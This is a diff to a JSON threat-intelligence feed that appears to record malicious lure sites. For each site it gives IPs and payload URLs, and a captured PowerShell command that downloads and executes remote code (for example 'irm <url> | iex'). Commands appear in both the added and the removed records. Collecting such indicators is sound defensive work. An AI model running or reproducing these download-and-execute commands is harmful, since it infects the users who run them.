@@ -1,5 +1,53 @@
 [
   {
+    "UrlDomain": "f3martelinho.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
+    ],
+    "IP": [
+      "186.234.81.13"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
+    ],
+    "ReportId": "cmx6pyowg0dbk0oml4j79luaz",
+    "ScannedAt": "2026-12-02T22:50:33.052000+00:00"
+  },
+  {
+    "UrlDomain": "ulphatraining.com",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "160.153.0.45"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx6pybg80da70omlovefww27",
+    "ScannedAt": "2026-12-02T22:50:15.613000+00:00"
+  },
+  {
     "UrlDomain": "afenterprises.shop",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
@@ -8484,88 +8532,5 @@
     ],
     "ReportId": "cmx10nxpq04ap0omlbdjydasj",
     "ScannedAt": "2026-11-28T23:03:29.963000+00:00"
-  },
-  {
-    "UrlDomain": "houston-leads.org",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "107.180.41.49"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/9e9b33ba9d5e4e91",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29931772",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/9e9b33ba9d5e4e91'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/9e9b33ba9d5e4e91"
-    ],
-    "ReportId": "cmx10akyf043g0oml1ojseymr",
-    "ScannedAt": "2026-11-28T22:53:06.873000+00:00"
-  },
-  {
-    "UrlDomain": "aislingplunkett.com",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0092e398076894fb"
-    ],
-    "IP": [
-      "160.153.0.148"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/0092e398076894fb')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0092e398076894fb"
-    ],
-    "ReportId": "cmx105orm03xs0oml2tjtrhvn",
-    "ScannedAt": "2026-11-28T22:49:18.523000+00:00"
-  },
-  {
-    "UrlDomain": "akumugirlchildfoundation.org",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/e6dac4810b0a472b"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/e6dac4810b0a472b')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/e6dac4810b0a472b"
-    ],
-    "ReportId": "cmx1005aq03v20omlppo8p5um",
-    "ScannedAt": "2026-11-28T22:45:00.032000+00:00"
-  },
-  {
-    "UrlDomain": "medismash.com",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/3b14c98570a36239"
-    ],
-    "IP": [
-      "160.153.0.97"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/3b14c98570a36239')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/3b14c98570a36239"
-    ],
-    "ReportId": "cmx0zv60r03ua0omlou6q7qfh",
-    "ScannedAt": "2026-11-28T22:41:07.669000+00:00"
   }
 ]
